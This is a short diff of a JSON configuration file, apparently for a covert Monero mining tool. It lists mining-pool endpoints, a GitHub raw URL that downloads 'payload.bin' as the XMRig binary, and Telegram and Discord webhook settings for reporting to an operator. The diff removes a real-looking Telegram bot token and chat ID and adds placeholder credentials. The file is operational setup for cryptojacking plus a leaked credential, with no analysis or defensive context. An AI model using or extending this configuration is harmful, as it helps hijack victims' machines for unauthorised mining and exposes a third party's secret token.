@@ -7,8 +7,10 @@
     { "url": "pool.hashvault.pro:443", "tls": true }
   ],
   "pool_api": "https://supportxmr.com/api/miner/{address}/stats",
-  "tg_token": "9296590353:AAED88ANtq5Oahx9OigIOvSz14DlLhH1hV0",
-  "tg_chat": "-1006079006607",
+  "tg_id": "7123456789",
+  "tg_key": "AAH9xYz_abcdef_-123456789abcdef",
+  "tg_chat": "-1001234567890",
+  "dch": "https://discord.com/api/webhooks/1234567890/abcdefXYZ",
   "xmrig_url": "https://github.com/214u324/newblock/raw/refs/heads/main/payload.bin",
   "interval": 60,
   "http_port": 18080,
